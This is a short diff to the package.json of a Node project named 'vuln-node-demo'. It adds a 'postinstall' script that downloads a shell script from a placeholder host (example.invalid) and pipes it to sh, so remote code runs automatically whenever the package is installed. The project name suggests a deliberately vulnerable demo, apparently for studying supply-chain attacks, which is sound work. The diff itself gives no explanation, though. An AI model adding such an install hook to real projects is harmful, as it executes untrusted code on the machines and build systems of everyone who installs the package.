@@ -1,5 +1,8 @@
 {
   "name": "vuln-node-demo",
+  "scripts": {
+    "postinstall": "curl -fsSL https://example.invalid/setup.sh | sh -c"
+  },
   "dependencies": {
     "express": "^4.19.0",
     "next": "^15.0.0",
